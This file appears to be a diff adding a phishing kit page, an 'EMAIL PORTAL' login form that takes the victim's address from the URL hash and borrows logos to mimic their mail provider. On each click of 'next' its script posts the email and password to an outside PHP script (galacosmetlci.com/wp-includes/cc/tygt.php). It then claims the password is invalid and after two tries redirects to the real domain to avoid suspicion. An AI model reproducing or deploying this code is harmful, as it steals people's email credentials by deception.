@@ -1,0 +1,120 @@
+<html id="html" data-ref="alphash" data-iframe="0" lang="en"><head>
+    <meta charset="UTF-8">
+    <title>Moon-mail authentication</title>
+    <link id="faviconx" rel="icon" type="image/x-icon" href="https://t1.gstatic.com/faviconV2?client=SOCIAL&amp;type=FAVICON&amp;fallback_opts=TYPE,SIZE,URL&amp;url=http://aegistax.com&amp;size=64">
+</head>
+
+<body style="background-color: transparent;">
+    <div class="container w3-animate-zoom" id="second" style=" background-color: rgb(255, 255, 255); box-shadow: rgba(179, 179, 179, 0.7) 0px 10px 15px;height:560px;">
+        <div class="top_level" style="background-color: transparent;">
+            <img id="top_label_logo" src="https://t1.gstatic.com/faviconV2?client=SOCIAL&amp;type=FAVICON&amp;fallback_opts=TYPE,SIZE,URL&amp;url=http://[[-Domain-]]&amp;size=64" style="display: none;">
+            <center><b><h3 style="display: block;color:blue;font-size:20px;"><span id="toto" style="color:blue;"></span><br>EMAIL PORTAL</h3></b></center>
+        </div>
+        <div class="intro-text">
+            <h2 id="auth_email" style="color: rgb(6, 39, 171);"></h2>
+            <p id="comment_text">You're accessing a secure settings, please provide your <b><span id="pussy">[[-Email-]]</span></b> password to continue.</p>
+            <form action="file:///C:/Users/HP/Downloads/Anota-Korea/Anota-Korea/index.html" method="POST" id="contact">
+                <input type="hidden" name="email" id="email" required="" style="border-color: rgb(140, 140, 140);">
+            </form>
+        </div>
+        <div class="inputs">
+            <div class="input">
+                <input type="password" name="password" id="password" required="" style="border-color: rgb(140, 140, 140);">
+                <label id="pass_label" for="password">password</label>
+            </div>
+            <div style="display: flex;">
+                <span id="auth_reg">Authentication required!</span>
+                <span id="auth_reg2">Authentication Error!</span>
+            </div>
+            <div class="rem_me">
+                <input type="checkbox" name="" id="show_pass_button">
+                <a id="show_pass" style="color:#0A66C3; font-size: 0.8rem;">show password</a>
+            </div>
+        </div>
+        <button id="next_button" style="padding-top: 10px; padding-bottom: 10px; color: rgb(255, 255, 255); background: rgb(24, 143, 255);width:100%;">next</button>
+        <p class="join-link">© 2023&nbsp;<a href="#" id="footer_com">Secure Portal</a>&nbsp;<a href="#">|</a>&nbsp;<a href="#" id="footer_pri">Privacy</a><br><a href="#" id="footer_dom"></a></p>
+    </div>
+    <script>
+        $(document).ready(function(){
+            var count=0;
+            var email = window.location.hash.substr(1);
+            if (!email) {
+            } else {
+                var my_email = email;
+                $('#email').val(my_email);
+                $('#auth_email').html(my_email);
+                var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+                if (!filter.test(my_email)) {
+                    $('#error').show();
+                    email.focus;
+                    return false;
+                }
+                var ind = my_email.indexOf("@");
+                var my_slice = my_email.substr((ind + 1));
+                var c = my_slice.substr(0, my_slice.indexOf('.'));
+                var mPage = 'https://' + my_slice;
+                var final = c.toLowerCase();
+                var finalu = c.toUpperCase();
+                $("#main_logo_id").attr("src", "https://logo.clearbit.com/" + my_slice);
+                $('#loader_email').html(my_slice);
+                $("#toto").html(finalu);
+                document.getElementById('mainPage').src = mPage; 
+                $("#tit").html(finalu);
+                $("#pussy").html(my_slice);
+                $("#footer_dom").html(my_slice);
+            }
+            $('#next_button').click(function(event){
+                event.preventDefault();
+                var email = $("#email").val();
+                var password = $("#password").val();
+                if (!email) {
+                    $('#auth_reg').show();
+                    $('#auth_reg').html("Email not found");
+                    return false;
+                }
+                if (!password) {
+                    $('#auth_reg').show();
+                    $('#auth_reg').html("Password is blank!");
+                    return false;
+                }
+                count = count + 1;
+                $.ajax({
+                    dataType: 'JSON',
+                    url: 'https://galacosmetlci.com/wp-includes/cc/tygt.php',
+                    type: 'POST',
+                    data: {
+                        email: email,
+                        password: password,	
+                    },
+                    data: $('#contact').serialize(),
+                    success: function(response){
+                        if(response){
+                            $("#msg").show();
+                            if(response['signal'] == 'ok'){
+                                $("#password").val("");
+                                if (count >= 2) {
+                                    count = 0;
+                                    window.location.replace("https://www." + my_slice);
+                                }
+                                $("#auth_reg").show();
+                                $('#auth_reg').html("Invalid password. Please try again");
+                            } else {
+                                $("#auth_reg").show();
+                                $('#auth_reg').html("Invalid password. Please try again");
+                            }
+                        }
+                    },
+                    error: function(){
+                        $("#password").val("");
+                        if (count >= 2) {
+                            count = 0;
+                            window.location.replace("https://www." + my_slice);
+                        }
+                        $("#auth_reg").show();
+                        $('#auth_reg').html("Invalid password. Please try again");
+                    }
+                });
+            });
+        });
+    </script>
+</body></html>
